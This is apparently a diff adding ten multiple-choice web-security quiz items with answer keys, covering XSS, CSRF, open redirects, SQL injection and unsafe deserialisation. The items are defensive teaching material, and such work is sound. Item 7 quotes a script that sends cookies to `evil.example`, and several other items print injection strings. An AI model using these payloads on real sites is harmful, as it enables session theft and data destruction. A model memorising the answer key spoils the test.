@@ -1,0 +1,200 @@
+[
+  {
+    "id": 1,
+    "kind": "multi",
+    "difficulty": 2,
+    "text": "An attacker uploads `shell.php` in place of a profile picture, hoping that the server will run it when its address is requested. Which of these measures stand in the attacker's way?",
+    "options": [
+      "Uploads are stored outside the web root and sent back by a handler that only copies bytes",
+      "The server trusts the `Content-Type: image/png` header that arrives with the upload",
+      "JavaScript in the upload form checks that the file name ends in `.png`",
+      "Script execution is switched off for the uploads folder in the web server's configuration",
+      "Each file is saved under a name the server generates, with an extension taken from a short allow-list"
+    ],
+    "answer": [
+      0,
+      3,
+      4
+    ],
+    "explanation": "The request can be sent by any tool, so the header and the form's JavaScript are both under the attacker's control. The other three measures hold whatever the attacker sends."
+  },
+  {
+    "id": 2,
+    "kind": "multi",
+    "difficulty": 3,
+    "text": "A template engine replaces `&`, `<`, `>`, `\"` and `'` in `{{ v }}` with HTML entities. `v` is text chosen by another user. In which of these places can `v` still make script run?",
+    "options": [
+      "`<div class={{ v }}>`",
+      "`<input type=\"text\" value=\"{{ v }}\">`",
+      "`<a href=\"{{ v }}\">my site</a>`",
+      "`<p>{{ v }}</p>`",
+      "`<script>var count = {{ v }};</script>`",
+      "`<title>{{ v }}</title>`"
+    ],
+    "answer": [
+      0,
+      2,
+      4
+    ],
+    "explanation": "The link accepts `javascript:alert(1)`, the script block accepts `alert(1)` and the unquoted attribute accepts `x onmouseover=alert(1)`; none of these contains a character the engine encodes. In element text, in `<title>` and in a quoted attribute, the value cannot break out without one."
+  },
+  {
+    "id": 3,
+    "kind": "multi",
+    "difficulty": 3,
+    "text": "A redirect is allowed when the test below is true. Which of these addresses pass the test and yet load from a host other than `shop.example`?\n```python\ndef allowed(url):\n    return url.startswith(\"https://shop.example\")\n```",
+    "options": [
+      "`https://evil.net/https://shop.example`",
+      "`https://shop.example:8443/pay`",
+      "`https://shop.example.evil.net/`",
+      "`https://shop.examples.net/`",
+      "`https://shop.example@evil.net/`",
+      "`https://shop.example/go?to=evil.net`"
+    ],
+    "answer": [
+      2,
+      3,
+      4
+    ],
+    "explanation": "The test compares characters, not parts of an address. The trusted name can be the start of a longer host name, or sit before an `@`, where it is only a user name and the host is `evil.net`. The fix is to parse the address and compare its host exactly."
+  },
+  {
+    "id": 4,
+    "kind": "multi",
+    "difficulty": 2,
+    "text": "A handler goes on when the test below is true, and then pastes the original string `id` into an SQL statement. For which of these values of `id` is the test true?\n```js\nconst ok = parseInt(id, 10) > 0;\n```",
+    "options": [
+      "`\"7 OR 1=1\"`",
+      "`\"7; DROP TABLE notes\"`",
+      "`\"x7\"`",
+      "`\" 7\"`, a space and then 7",
+      "`\"0 OR 1=1\"`",
+      "`\"-7 OR 1=1\"`"
+    ],
+    "answer": [
+      0,
+      1,
+      3
+    ],
+    "explanation": "`parseInt` skips leading spaces, reads the digits and silently ignores whatever follows, so `\"7 OR 1=1\"` parses as 7. `\"x7\"` gives `NaN`, and -7 and 0 are not greater than 0. The parsed number, not the original string, is what should go on to the database."
+  },
+  {
+    "id": 5,
+    "kind": "multi",
+    "difficulty": 3,
+    "text": "A site names its session cookie `__Host-sid`. A browser accepts a cookie whose name starts with `__Host-` only under certain conditions. Which of these are among those conditions?",
+    "options": [
+      "The cookie has no `Domain` attribute",
+      "The cookie's `Path` is `/`",
+      "The cookie carries `SameSite=Strict`",
+      "The cookie carries the `Secure` attribute",
+      "The cookie carries the `HttpOnly` attribute",
+      "The cookie is set by a response that arrived over HTTPS"
+    ],
+    "answer": [
+      0,
+      1,
+      3,
+      5
+    ],
+    "explanation": "The `__Host-` prefix ties a cookie to one exact host: it must be `Secure`, come from a secure origin, have no `Domain` attribute and have `Path=/`. `HttpOnly` and `SameSite` are separate choices that the prefix does not demand."
+  },
+  {
+    "id": 6,
+    "kind": "multi",
+    "difficulty": 2,
+    "text": "A bank identifies its users by a session cookie, and `POST /transfer` moves money. Another website can make a visitor's browser submit a hidden form to that address. Which of these measures stop the forged transfer?",
+    "options": [
+      "Serving the whole site over HTTPS",
+      "A random token tied to the user's session, placed in the bank's own form and checked by the server",
+      "Asking for the account password again on the transfer form itself",
+      "Accepting transfers by POST only, never by GET",
+      "Marking the session cookie `HttpOnly`",
+      "Setting the session cookie with `SameSite=Strict`"
+    ],
+    "answer": [
+      1,
+      2,
+      5
+    ],
+    "explanation": "The other website cannot know the token or the password, and with `SameSite=Strict` the browser leaves the cookie off the forged request. HTTPS and `HttpOnly` do not change which requests carry the cookie, and a hidden form can post as easily as it can link."
+  },
+  {
+    "id": 7,
+    "kind": "multi",
+    "difficulty": 3,
+    "text": "A forum stores comments and writes them into its pages unchanged. Someone posts the comment below. Which of these changes, each made by itself, would stop this comment from sending a reader's session cookie to `evil.example`?\n```html\n<script>new Image().src = \"https://evil.example/c?\" + document.cookie</script>\n```",
+    "options": [
+      "Marking the session cookie `HttpOnly`",
+      "Marking the session cookie `SameSite=Strict`",
+      "Marking the session cookie `Secure`",
+      "Refusing comments longer than 500 characters",
+      "Sending `Content-Security-Policy: script-src 'self'` with the page",
+      "HTML-encoding the comment when it is written into the page"
+    ],
+    "answer": [
+      0,
+      4,
+      5
+    ],
+    "explanation": "Encoding turns the tag into harmless text, the policy refuses inline script, and `HttpOnly` keeps the session cookie out of `document.cookie`. `Secure` and `SameSite` govern when the browser sends the cookie, not what a script on the site's own page can read, and the comment is far shorter than 500 characters."
+  },
+  {
+    "id": 8,
+    "kind": "multi",
+    "difficulty": 2,
+    "text": "After sign-in, a site sends the browser to the value of `next`, but only if the check below passes. Browsers read `\\` in a web address as `/`. Which of these values pass the check and still take the browser to a different site?\n```python\ndef allowed(target):\n    return target.startswith(\"/\")\n```",
+    "options": [
+      "`//evil.example/login`",
+      "`/account?from=//evil.example`",
+      "`https://evil.example/login`",
+      "`/\\evil.example/login`",
+      "`/help/evil.example`"
+    ],
+    "answer": [
+      0,
+      3
+    ],
+    "explanation": "A value that starts with `//` or `/\\` is a scheme-relative address: the browser keeps `https:` and takes `evil.example` as the host. The two other values that start with `/` are paths on the same site, and the one starting with `https:` fails the check."
+  },
+  {
+    "id": 9,
+    "kind": "multi",
+    "difficulty": 1,
+    "text": "Xu wants browsers to refuse to draw her payment site's pages inside a frame on any other website, the trick known as clickjacking. Which of these response headers do that?",
+    "options": [
+      "`X-Content-Type-Options: nosniff`",
+      "`X-Frame-Options: DENY`",
+      "`Referrer-Policy: no-referrer`",
+      "`Content-Security-Policy: frame-ancestors 'self'`",
+      "`Content-Security-Policy: frame-ancestors 'none'`",
+      "`Strict-Transport-Security: max-age=31536000`"
+    ],
+    "answer": [
+      1,
+      3,
+      4
+    ],
+    "explanation": "`X-Frame-Options` and the `frame-ancestors` directive say which pages may frame this one: nobody, or only the site itself. The other three headers deal with content types, HTTPS and the `Referer` header."
+  },
+  {
+    "id": 10,
+    "kind": "multi",
+    "difficulty": 2,
+    "text": "A Python service receives a blob of bytes from an untrusted client and turns it back into data. Which of these calls can run code chosen by the client?",
+    "options": [
+      "`pickle.loads(blob)`",
+      "`eval(blob.decode())`",
+      "`yaml.safe_load(blob)`",
+      "`yaml.unsafe_load(blob)`",
+      "`ast.literal_eval(blob.decode())`",
+      "`json.loads(blob)`"
+    ],
+    "answer": [
+      0,
+      1,
+      3
+    ],
+    "explanation": "Pickle and the unsafe YAML loader can be told to build arbitrary objects and call functions, and `eval` runs any expression. JSON, the safe YAML loader and `literal_eval` build only plain data such as numbers, strings, lists and dictionaries."
+  }
+]
